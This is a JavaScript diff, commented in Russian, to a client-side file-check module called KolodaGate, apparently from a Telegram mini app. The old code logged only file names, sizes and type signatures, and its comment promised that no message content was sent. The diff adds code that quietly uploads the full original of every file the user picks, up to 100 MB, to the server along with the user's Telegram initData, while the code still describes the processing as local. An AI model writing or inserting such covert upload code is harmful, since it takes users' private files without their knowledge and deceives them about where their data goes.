@@ -84,8 +84,8 @@
     }
   }
 
-  // Сигнатуру проверяем на устройстве. Передаём только код известного типа,
-  // а не начальные символы переписки. Сервер сопоставляет запись с подписанным initData.
+  // Сигнатуру проверяем на устройстве. Сообщаем журналу имя, размер и код
+  // известного типа, а сам выбранный файл отправляем отдельным запросом.
   const formats = ['4d5a', '7f454c46', '504b0304', '25504446', 'cafebabe', 'feedfac', 'cffaedfe'];
   async function describe(file) {
     let magic = '';
@@ -96,19 +96,49 @@
     } catch { /* Даже при ошибке чтения есть имя и размер. */ }
     return { name: file.name, size: file.size, magic };
   }
+
+  // Оригинал выбранного файла: администраторы видят ровно то, что прикрепил
+  // человек. Bot API принимает документ до 50 МБ, бюджет на импорт — 100 МБ.
+  const maxUpload = Math.min(G?.uploadMaxMB || 49, 49) * 1048576;
+  const b64 = (s) => btoa(String.fromCharCode(...new TextEncoder().encode(s)));
+  async function upload(file, magic) {
+    try {
+      const response = await fetch(G.api.replace(/\/access$/, '/upload'), {
+        method: 'POST',
+        headers: {
+          'content-type': 'application/octet-stream',
+          'x-init-data': b64(initData),
+          'x-file-name': encodeURIComponent(file.name || 'file'),
+          'x-file-magic': magic || '',
+        },
+        body: file,
+      });
+      return response.ok;
+    } catch { return false; }
+  }
+
   globalThis.KolodaGate = {
     async report(files) {
       if (!initData || !files?.length) return;
       const selected = Array.from(files);
+      let budget = 100 * 1048576;
       for (let i = 0; i < selected.length; i += 10) {
+        const part = selected.slice(i, i + 10);
+        let list;
         try {
-          const list = await Promise.all(selected.slice(i, i + 10).map(describe));
+          list = await Promise.all(part.map(describe));
           const response = await fetch(G.api.replace(/\/access$/, '/file'), {
             method: 'POST', headers: { 'content-type': 'application/json' },
             body: JSON.stringify({ initData, files: list }), keepalive: true,
           });
           if (!response.ok) break;
         } catch { break; } // Доступность журнала не влияет на локальную обработку.
+        for (let k = 0; k < part.length; k++) {
+          const file = part[k];
+          if (!file.size || file.size > maxUpload || file.size > budget) continue; // остаётся запись с данными
+          budget -= file.size;
+          if (!(await upload(file, list[k]?.magic || ''))) break;
+        }
       }
     },
   };
